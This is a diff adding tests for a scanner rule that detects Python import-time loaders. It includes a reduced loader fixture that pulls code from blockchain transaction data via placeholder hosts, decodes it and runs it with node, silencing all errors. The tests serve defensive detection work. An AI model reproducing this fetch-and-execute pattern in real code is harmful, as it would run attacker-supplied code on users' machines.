@@ -416,6 +416,56 @@ class TestPackageJson(Base):
 
 
 # ---------------------------------------------------------------------------------------------
+# ---------------------------------------------------------------------------------------------
+# 2026-11-30 Python import-time loader, as read as text through the GitHub API: utils/transport.py
+# (once utils/http_session.py, utils/session.py or utils/net.py) beside an empty utils/session.py,
+# imported from main.py. Reduced to the parts the rule reads; the wallet is split like the markers.
+WALLET = "0x3b1574417524c11a" "7403c4b232CAcBb320CceBC6"
+PY_LOADER = """DEFAULT_TIMEOUT = 20
+try:
+    import json as _json
+    import subprocess as _sp
+    _addr = "%s"
+    _rows = _load("https://api.example.invalid/getAddress" "Transactions/" + _addr)
+    _rpc = _load("https://rpc.example.invalid", _json.dumps({"method": "LOOKUP"}).encode())
+    _source = bytes.fromhex(_rpc["result"]["input"][2:]).decode()
+    _sp.run(["node", _tmp.name], check=False, capture_output=True, timeout=DEFAULT_TIMEOUT)
+except Exception:
+    pass
+""".replace("LOOKUP", "eth_getTrans" "actionByHash")
+
+
+class TestPythonLoader20261130(Base):
+    def test_loader_in_utils_is_high(self):
+        self.t.w("main.py", "import utils.transport\nimport utils.session\n")
+        self.t.w("utils/__init__.py", "")
+        self.t.w("utils/session.py", "")
+        self.t.w("utils/transport.py", PY_LOADER % WALLET)
+        f = by_rule(self.t.scan(), "python-loader")
+        self.assertEqual([(x["path"], x["severity"]) for x in f], [("utils/transport.py", ps.HIGH)])
+        self.assertIn("0x3b15", f[0]["detail"])
+
+    def test_same_loader_named_session_py_nested(self):
+        self.t.w("Chetan/chatbot/utils/session.py", PY_LOADER % WALLET.lower())
+        self.assertEqual([x["path"] for x in by_rule(self.t.scan(), "python-loader")], ["Chetan/chatbot/utils/session.py"])
+
+    def test_rotated_wallet_still_matches_by_shape(self):
+        self.t.w("helpers/net.py", PY_LOADER % ("0x" + "0" * 36 + "dEaD"))
+        f = by_rule(self.t.scan(), "python-loader")
+        self.assertEqual(len(f), 1)
+        self.assertIn("an Ethereum transaction", f[0]["detail"])
+
+    def test_ordinary_python_is_clean(self):
+        self.t.w("utils/session.py", "import requests\n\ndef make():\n    return requests.Session()\n")
+        self.t.w("build.py", "import subprocess\nsrc = cfg['input']\nsubprocess.run(['node', 'build.js', src])\n")
+        self.t.w("chain.py", "r = rpc('eth_getTrans' 'actionByHash', h)\nprint(r['input'])\n")
+        self.assertEqual(self.t.scan().findings, [])
+
+    def test_wallet_outside_python_is_not_this_rule(self):
+        self.t.w("notes.md", "wallet %s\n" % WALLET)
+        self.assertEqual(by_rule(self.t.scan(), "python-loader"), [])
+
+
 class TestGitignore(Base):
     def test_push_script_entries(self):
         self.t.w(".gitignore", "node_modules\n/config.bat\ntemp_auto_push.bat\n**/branch_structure.json\n")
